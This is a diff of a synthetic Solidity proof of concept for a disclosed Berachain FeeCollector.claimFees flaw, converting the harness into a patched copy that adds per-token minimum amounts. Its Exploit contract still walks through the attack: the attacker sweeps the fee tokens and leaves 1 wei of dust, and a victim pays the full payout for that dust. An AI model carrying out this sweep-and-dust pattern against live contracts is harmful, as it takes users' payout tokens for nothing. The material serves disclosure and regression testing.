@@ -1,13 +1,13 @@
 // SPDX-License-Identifier: MIT
 pragma solidity 0.8.27;
 
-/*  Berachain FeeCollector.claimFees pulls payoutAmount of the payout token and
-    then sends the full fee-token balance. There is no minimum (Spearbit, Oct 2024).
+/*  PATCHED copy. FeeCollector.claimFees now takes per-token minAmounts and
+    checks each fee-token balance before it pulls payoutAmount (Spearbit, Oct 2024).
     SYNTHETIC, cheatcode-free, one transaction.
     The collector holds 1,000 fee tokens. The caller pays 1,000 payout tokens.
     A first claim takes the 1,000 and leaves 1 wei of dust. The victim's claim
-    still pays the full 1,000 and receives 1 wei. The control claim requires
-    1,000 fee tokens out and reverts, so that payer keeps the 1,000. */
+    asks for at least 1,000 fee tokens, so it reverts with "slippage" before
+    any payout is taken. */
 
 contract Erc20 {
     string public symbol;
@@ -82,8 +82,8 @@ contract Payer {
         Erc20(token).approve(spender, amount);
     }
 
-    function claim(address collector, address[] calldata feeTokens) external {
-        IFeeCollectorV1(collector).claimFees(address(this), feeTokens);
+    function claim(address collector, address[] calldata feeTokens, uint256[] calldata minAmounts) external {
+        FeeCollector(collector).claimFees(address(this), feeTokens, minAmounts);
     }
 
     function donate(address token, address to, uint256 amount) external {
@@ -93,7 +93,7 @@ contract Payer {
     function claimWithMin(address collector, address[] calldata feeTokens, uint256 minOut) external {
         Erc20 fee = Erc20(feeTokens[0]);
         uint256 beforeBal = fee.balanceOf(address(this));
-        IFeeCollectorV1(collector).claimFees(address(this), feeTokens);
+        FeeCollector(collector).claimFees(address(this), feeTokens, new uint256[](feeTokens.length));
         require(fee.balanceOf(address(this)) - beforeBal >= minOut, "slippage");
     }
 }
@@ -144,13 +144,16 @@ contract Exploit {
     function run() external {
         address[] memory fees = new address[](1);
         fees[0] = address(feeToken);
+        // Each payer now passes the fix's minimum: at least the 1,000 fees it pays for.
+        uint256[] memory mins = new uint256[](1);
+        mins[0] = PAYOUT;
         require(feeToken.balanceOf(address(buggy)) == PAYOUT, "stock");
-        attacker.claim(address(buggy), fees);
+        attacker.claim(address(buggy), fees, mins);
         attackerFees = feeToken.balanceOf(address(attacker));
         require(attackerFees == PAYOUT, "swept");
         attacker.donate(address(feeToken), address(buggy), 1);
         require(feeToken.balanceOf(address(buggy)) == 1, "one wei");
-        victim.claim(address(buggy), fees);
+        victim.claim(address(buggy), fees, mins);
         victimFees = feeToken.balanceOf(address(victim));
         require(victimFees == 1, "dust out");
         victimPayoutLeft = payout.balanceOf(address(victim));
@@ -168,11 +171,4 @@ contract Exploit {
         harm.mint(SINK, lost);
         require(harm.balanceOf(SINK) == PAYOUT, "marked");
     }
-}
-
-// The pre-fix claimFees entry point. The attacker and the victim keep sending the
-// same calldata (same selector and arguments) as in the vulnerable run; the patched
-// FeeCollector no longer exposes it.
-interface IFeeCollectorV1 {
-    function claimFees(address recipient, address[] calldata feeTokens) external;
 }
